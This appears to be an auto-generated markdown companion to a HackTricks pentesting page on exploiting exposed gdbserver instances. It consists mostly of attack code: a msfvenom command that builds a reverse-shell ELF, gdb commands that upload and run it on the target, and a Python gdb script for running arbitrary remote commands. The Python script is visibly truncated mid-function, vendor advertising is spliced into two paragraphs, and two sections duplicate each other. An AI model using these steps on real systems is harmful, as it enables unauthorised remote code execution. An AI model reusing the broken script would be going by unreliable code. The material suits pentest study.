@@ -1,0 +1,195 @@
+# Pentesting Remote GdbServer
+
+> Companion write-up derived from a structured playbook.
+> Technique ID: `TECH-39EEC1CEED05249C`
+> Repository: shishirsub10/hacktricks
+> Original path: network-services-pentesting/pentesting-remote-gdbserver.md
+> Source: https://github.com/shishirsub10/hacktricks/blob/fcad8c5032a6cd8acbc7efe7ec98c91c36953915/network-services-pentesting/pentesting-remote-gdbserver.md
+> License: custom/see LICENSE
+> Validation: unverified
+> Verification: imported
+> Category: miscellaneous
+
+**Category:** `miscellaneous`
+**Subcategory:** `encoding`
+**Platform:** Unknown
+**Difficulty:** 
+
+## Description
+
+gdbserver is a tool that enables the debugging of programs remotely. It runs alongside the program that needs debugging on the same system, known as the "target." This setup allows the GNU Debugger to connect from a different machine, the "host," where the source code and a binary copy of the debugged program are stored. The connection between gdbserver and the debugger can be made over TCP or a serial line, allowing for versatile debugging setups. You can make a gdbserver listen in any port and at the moment nmap is not capable of recognising the service.
+
+## Concept
+
+gdbserver is a tool that enables the debugging of programs remotely. It runs alongside the program that needs debugging on the same system, known as the "target." This setup allows the GNU Debugger to connect from a different machine, the "host," where the source code and a binary copy of the debugged program are stored. The connection between gdbserver and the debugger can be made over TCP or a serial line, allowing for versatile debugging setups. You can make a gdbserver listen in any port and at the moment nmap is not capable of recognising the service.
+
+## Objective
+
+Reproduce the documented solution for Pentesting Remote GdbServer and recover the flag.
+
+## Validation Notes
+
+Extracted from a public write-up; not independently reproduced or executed in a challenge environment.
+
+## Indicators
+
+- Upload and Execute
+- Execute arbitrary commands
+- Execute arbitrary commands (command 2)
+
+## Tools
+
+nmap, python, gdb, file, dig
+
+## Phases
+
+### exploitation: Upload and Execute
+
+You can easily create an elf backdoor with msfvenom, upload it and execute is:
+
+```bash
+# Trick shared by @B1n4rySh4d0w
+msfvenom -p linux/x64/shell_reverse_tcp LHOST={target_ip} LPORT=4444 PrependFork=true -f elf -o binary.elf
+
+chmod +x binary.elf
+
+gdb binary.elf
+
+# Set remote debuger target
+target extended-remote {target_ip}:1337
+
+# Upload elf file
+remote put binary.elf binary.elf
+
+# Set remote executable file
+set remote exec-file /home/user/binary.elf
+
+# Execute reverse shell executable
+run
+
+# You should get your reverse-shell
+```
+
+### analysis: Execute arbitrary commands
+
+There is another way to make the debugger execute arbitrary commands via a python custom script taken from here. First of all create locally this script: {% code title="remote-cmd.py" %} Instantly available setup for vulnerability assessment & penetration testing. Run a full pentest from anywhere with 20+ tools & features that go from recon to reporting. We don't replace pentesters - we develop custom tools, detection & exploitation modules to give them back some time to dig deeper, pop shells,
+
+```bash
+# Given remote terminal running `gdbserver :2345 ./remote_executable`, we connect to that server.
+target extended-remote {target_ip}:2345
+
+# Load our custom gdb command `rcmd`.
+source ./remote-cmd.py
+
+# Change to a trusty binary and run it to load it
+set remote exec-file /bin/bash
+r
+
+# Run until a point where libc has been loaded on the remote process, e.g. start of main().
+tb main
+r
+
+# Run the remote command, e.g. `ls`.
+rcmd ls
+```
+
+### analysis: Execute arbitrary commands (command 2)
+
+There is another way to make the debugger execute arbitrary commands via a python custom script taken from here. First of all create locally this script: {% code title="remote-cmd.py" %} Instantly available setup for vulnerability assessment & penetration testing. Run a full pentest from anywhere with 20+ tools & features that go from recon to reporting. We don't replace pentesters - we develop custom tools, detection & exploitation modules to give them back some time to dig deeper, pop shells,
+
+```python
+#!/usr/bin/env python3
+
+import gdb
+import re
+import traceback
+import uuid
+
+class RemoteCmd(gdb.Command):
+    def __init__(self):
+        self.addresses = {}
+
+        self.tmp_file = f'/tmp/{uuid.uuid4().hex}'
+        gdb.write(f"Using tmp output file: {self.tmp_file}.\n")
+
+        gdb.execute("set detach-on-fork off")
+        gdb.execute("set follow-fork-mode parent")
+
+        gdb.execute("set max-value-size unlimited")
+        gdb.execute("set pagination off")
+        gdb.execute("set print elements 0")
+        gdb.execute("set print repeats 0")
+
+        super(RemoteCmd, self).__init__("rcmd", gdb.COMMAND_USER)
+
+    def preload(self):
+        for symbol in [
+            "close",
+            "execl",
+            "fork",
+            "free",
+            "lseek",
+            "malloc",
+            "open",
+            "read",
+        ]:
+            self.load(symbol)
+
+    def load(self, symbol):
+        if symbol not in self.addresses:
+            address_string = gdb.execute(f"info address {symbol}", to_string=True)
+            match = re.match(
+                f'Symbol "{symbol}" is at ([0-9a-fx]+) .*', address_string, re.IGNORECASE
+            )
+            if match and len(match.groups()) > 0:
+                self.addresses[symbol] = match.groups()[0]
+            else:
+                raise RuntimeError(f'Could not retrieve address for symbol "{symbol}".')
+
+        return self.addresses[symbol]
+
+    def output(self):
+        # From `fcntl-linux.h`
+        O_RDONLY = 0
+        gdb.execute(
+            f'set $fd = (int){self.load("open")}("{self.tmp_file}", {O_RDONLY})'
+        )
+
+        # From `stdio.h`
+        SEEK_SET = 0
+        SEEK_END = 2
+        gdb.execute(f'set $len = (int){self.load("lseek")}($fd, 0, {SEEK_END})')
+        gdb.execute(f'call (int){self.load("lseek")}($fd, 0, {SEEK_SET})')
+        if int(gdb.convenience_variable("len")) {self.tmp_file} 2>&1", (char*)0)'
+                )
+            except gdb.error as e:
+                if (
+                    "The program being debugged exited while in a function called from GDB"
+                    in str(e)
+                ):
+                    pass
+                else:
+                    raise e
+            finally:
+                gdb.execute(f"inferior {parent_inferior.num}")
+                gdb.execute(f"remove-inferiors {child_inferior.num}")
+
+            self.output()
+        except Exception as e:
+            gdb.write("".join(traceback.TracebackException.from_exception(e).format()))
+            raise e
+        finally:
+            gdb.execute(f'set auto-solib-add {"on" if is_auto_solib_add else "off"}')
+
+RemoteCmd()
+```
+
+## Source
+
+- Repository: `shishirsub10/hacktricks`
+- Path: `network-services-pentesting/pentesting-remote-gdbserver.md`
+- Commit: `fcad8c5032a6cd8acbc7efe7ec98c91c36953915`
+- URL: https://github.com/shishirsub10/hacktricks/blob/fcad8c5032a6cd8acbc7efe7ec98c91c36953915/network-services-pentesting/pentesting-remote-gdbserver.md
+
+This companion is a derived methodology document, not a copy of the
+original article. See the source URL for the author's full text.
